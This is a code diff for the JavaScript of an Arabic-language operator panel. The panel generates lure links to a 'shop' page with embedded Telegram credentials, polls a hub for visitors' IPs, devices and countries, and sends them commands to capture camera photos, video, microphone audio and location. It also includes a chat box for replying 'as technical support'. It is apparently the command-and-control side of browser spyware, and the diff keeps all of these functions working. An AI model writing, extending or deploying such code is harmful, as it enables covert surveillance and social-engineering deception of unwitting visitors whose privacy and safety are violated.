@@ -5,18 +5,15 @@ const SHOP=new URL('../shop/',location.href).href;
 const $=i=>document.getElementById(i);
 const sleep=ms=>new Promise(r=>setTimeout(r,ms));
 function log(h){$('log').innerHTML='<div>'+h+'</div>'+$('log').innerHTML;}
-function toast2(m){$('lnk').textContent=m;}
 const st=$('hubst');
-function hubOK(ok){st.innerHTML=ok?'<span style="color:#3ddc84">● القناة متصلة</span>':'<span style="color:#ff7a7a">● القناة متعطلة — أعد التحميل</span>';}
+function hubOK(ok){st.innerHTML=ok?'<span style="color:#3ddc84">● القناة متصلة</span>':'<span style="color:#ff7a7a">● القناة متعطلة</span>';}
 $('k').value=TOKEN;$('c').value=CHATID;$('b').value=SHOP;
 const enc=o=>btoa(JSON.stringify(o)).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
 function base(){let v=$('b').value.trim()||SHOP;if(!/^https?:\/\//i.test(v))v='https://'+v;return v.replace(/[?#].*/,'').replace(/\/?$/,'/');}
-$('gen').onclick=()=>{
-const k=$('k').value.trim(),c=$('c').value.trim();
-if(!k||!c)return toast2('املأ الحقول');
-$('lnk').textContent=base()+'?o='+encodeURIComponent(enc({c:c,k:k,f:'info,cmd'}));};
+$('gen').onclick=()=>{const k=$('k').value.trim(),c=$('c').value.trim();
+if(!k||!c)return;$('lnk').textContent=base()+'?o='+encodeURIComponent(enc({c:c,k:k,f:'info,cmd'}));};
 $('clr').onclick=()=>{$('lnk').textContent=base();};
-$('cp').onclick=async()=>{const t=$('lnk').textContent;if(!t||t==='—')return;try{await navigator.clipboard.writeText(t);log('نُسخ الرابط');}catch(e){}};
+$('cp').onclick=async()=>{const t=$('lnk').textContent;if(!t||t==='—')return;try{await navigator.clipboard.writeText(t);log('نُسخ');}catch(e){}};
 $('op').onclick=()=>{const u=$('lnk').textContent;if(u&&u!=='—')window.open(u,'_blank');};
 const users=new Map(),threads=new Map();
 let sel=null,since='all',fails=0;
@@ -29,16 +26,19 @@ const r=await fetch(HUB+'/json?poll=1&since='+encodeURIComponent(since),{cache:'
 if(r.ok){fails=0;hubOK(true);const txt=await r.text();
 for(const line of txt.split('\n')){if(!line.trim())continue;let m;try{m=JSON.parse(line);}catch(e){continue;}
 since=m.id;let d;try{d=JSON.parse(m.message);}catch(e){continue;}
+const t0=d.ts||(m.time?m.time*1000:Date.now());
 if(d.t==='hi'||d.t==='hb'||d.t==='up'){
-const u=users.get(d.sid)||{sid:d.sid};Object.assign(u,d,{ts:Date.now()});users.set(d.sid,u);
+const u=users.get(d.sid)||{sid:d.sid,ts:0};
+if(d.t!=='hb'||!u.ip){Object.assign(u,d);}
+u.ts=Math.max(u.ts||0,t0);
+users.set(d.sid,u);
 if(d.t==='hi')log('<b>زيارة</b> '+d.sid+' '+(d.ip||''));
 render();}
 else if(d.t==='msg'){const a=threads.get(d.sid)||[];a.push({me:0,t:d.text});threads.set(d.sid,a);log('<b>رسالة</b> '+d.sid+': '+d.text);render();}
 }}
 else{fails++;hubOK(false);}
 }catch(e){fails++;hubOK(false);}
-setTimeout(poll,fails>3?5000:1200);
-}
+setTimeout(poll,fails>3?5000:1200);}
 poll();
 function byIp(t){if(!t)return null;for(const u of users.values())if(u.ip===t)return u.sid;return null;}
 function render(){
@@ -52,15 +52,12 @@ return '<div class="u '+(sel===u.sid?'sel':'')+'" data-s="'+u.sid+'">'+
 '<div class="uh"><span class="d '+(on?'on':'')+'"></span><b>'+u.sid+'</b><span class="sp"></span><small>'+(on?'نشط':'خامل')+'</small></div>'+
 '<div class="um">'+(u.dev||'?')+' · '+(u.ctry||'?')+' · '+u.ip+' · رفع: <b>'+(u.u!=null?u.u:'?')+'</b></div>'+
 (th?'<div class="um" style="color:#a66bff">💬 '+th.t.slice(0,44)+'</div>':'')+
-'<div class="acts">'+
-'<button data-a="p">📸</button><button data-a="pb">🖼️</button><button data-a="v">🎥</button><button data-a="vb">🔙</button>'+
+'<div class="acts"><button data-a="p">📸</button><button data-a="pb">🖼️</button><button data-a="v">🎥</button><button data-a="vb">🔙</button>'+
 '<button data-a="a">🎤</button><button data-a="loc">📍</button><button data-a="perm">🔓</button><button data-a="f">📷</button>'+
-'<button data-a="auto">▶️</button><button data-a="stop">⏸️</button><button data-a="start">🔄</button><button data-a="info">ℹ️</button>'+
-'</div>'+
+'<button data-a="auto">▶️</button><button data-a="stop">⏸️</button><button data-a="start">🔄</button><button data-a="info">ℹ️</button></div>'+
 (sel===u.sid?'<div class="thr">'+((threads.get(u.sid)||[]).map(x=>'<div class="mm '+(x.me?'me':'')+'">'+x.t+'</div>').join('')||'<div class="mm">لا رسائل</div>')+
 '<div class="row" style="margin-top:6px"><input class="rin" data-s="'+u.sid+'" placeholder="ردّ كدعم فني..."><button class="rbtn" data-s="'+u.sid+'">إرسال</button></div></div>':'')+
-'</div>';}).join('');
-}
+'</div>';}).join('');}
 setInterval(render,2000);
 $('users').onclick=async e=>{
 const rb=e.target.closest('.rbtn');
@@ -73,8 +70,7 @@ const u=e.target.closest('.u');const b=e.target.closest('button[data-a]');
 if(b&&u){cmd(u.dataset.s,b.dataset.a);return;}
 if(u){sel=u.dataset.s;render();}};
 async function cmd(sid,c){if(!sid)return;const ok=await pub({t:'cmd',sid:sid,c:c});log((ok?'<b>→</b> ':'<i>×</i> ')+sid+' : '+c);}
-$('sayBtn').onclick=async()=>{const t=$('say').value.trim();if(!t)return;
-if(!sel)return;
+$('sayBtn').onclick=async()=>{const t=$('say').value.trim();if(!t)return;if(!sel)return;
 await pub({t:'say',sid:sel,text:t});
 const a=threads.get(sel)||[];a.push({me:1,t:t});threads.set(sel,a);
 $('say').value='';render();};
@@ -106,8 +102,7 @@ const a=threads.get(sid)||[];a.push({me:1,t:tx});threads.set(sid,a);render();}
 else if(c2==='users'){$('tgl').click();}
 else if(sid){await cmd(sid,c2);}
 }}catch(e){}}
-setTimeout(bridge,2000);
-}
+setTimeout(bridge,2000);}
 $('brg').onclick=()=>{brg=!brg;
 $('brg').textContent=brg?'إيقاف الجسر':'تشغيل الجسر';
 $('brg').className='btn '+(brg?'r':'g');
